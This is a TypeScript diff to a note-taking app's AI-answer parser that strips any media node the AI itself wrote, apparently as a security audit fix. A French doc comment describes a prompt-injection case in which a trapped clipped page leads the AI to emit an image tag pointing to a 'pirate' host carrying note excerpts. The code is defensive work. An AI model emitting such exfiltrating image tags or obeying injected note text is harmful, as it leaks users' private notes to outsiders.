@@ -63,7 +63,30 @@ export function parseAnswer(raw: string): JSONContent[] {
   let t = String(raw || '').trim().replace(/^```(?:html)?\s*\n?/i, '').replace(/\n?```\s*$/, '').trim()
   if (!/<(p|h[1-6]|ul|ol|table|pre|div|blockquote)\b/i.test(t)) t = mdLite(t)
   const doc = generateJSON(t, extensions())
-  return (doc.content ?? []).filter((n: JSONContent) => !(n.type === 'paragraph' && !n.content?.length))
+  return dropMedia(doc.content ?? []).filter((n: JSONContent) => !(n.type === 'paragraph' && !n.content?.length))
+}
+
+/** audit 0.3.8 : texte mis à la place d'un média écrit par l'IA (jamais un marqueur : ne peut pas redevenir un objet). */
+export const MEDIA_DROPPED = '🚫 Image ou média extérieur retiré de la réponse'
+/** audit 0.3.8 : nœuds qui chargent ou portent une adresse (image, dessin, vidéo, HTML brut, pièce jointe). */
+const MEDIA_NODES = new Set([...Object.keys(BLOCK_OBJ), ...Object.keys(INLINE_OBJ).filter((k) => k !== 'noteLink')])
+
+/**
+ * audit 0.3.8 : une réponse de l'IA ne garde AUCUN média qu'elle aurait écrit elle-même. Une note piégée
+ * (page clippée, document importé) peut lui faire écrire `<img src="https://pirate/?q=extraits des notes">` :
+ * l'image serait demandée dès l'affichage, sans clic. Seuls les marqueurs [img:N]… (objets de la note,
+ * remis par `restore`) donnent des médias. Les liens cliquables (marque link) restent.
+ */
+export function dropMedia(content: JSONContent[]): JSONContent[] {
+  const out: JSONContent[] = []
+  for (const n of content) {
+    if (n.type && MEDIA_NODES.has(n.type)) {
+      out.push(INLINE_OBJ[n.type] ? { type: 'text', text: MEDIA_DROPPED } : { type: 'paragraph', content: [{ type: 'text', text: MEDIA_DROPPED }] })
+      continue
+    }
+    out.push(n.content ? { ...n, content: dropMedia(n.content) } : n)
+  }
+  return out
 }
 
 const escH = (s: string) => s.replace(/[&<>]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;' })[c]!)
